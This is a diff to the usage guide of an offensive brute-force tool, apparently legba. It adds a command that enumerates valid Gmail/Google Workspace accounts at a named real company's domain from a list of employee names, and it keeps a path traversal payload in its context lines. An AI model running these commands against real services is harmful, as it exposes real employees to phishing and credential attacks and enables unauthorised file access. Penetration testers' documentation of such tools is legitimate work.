@@ -42,7 +42,6 @@ legba http.basic \
     --target http://localhost:8888/
 ```
 
-
 ### NTLM Authentication
 
 HTTP Request with NTLMv1 Authentication:
@@ -105,6 +104,17 @@ file?filename=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c.
 ...
 ... and so on ...
 ...
+```
+
+Google Suite / GMail valid accounts enumeration:
+
+```sh
+legba http.enum \
+    --payloads data/employees-names.txt \
+    --http-success-string "COMPASS" \
+    --http-success-codes 204 \
+    --quiet \
+    --target "https://mail.google.com/mail/gxlu?email={PAYLOAD}@broadcom.com" 
 ```
 
 ### Misc HTTP Requests
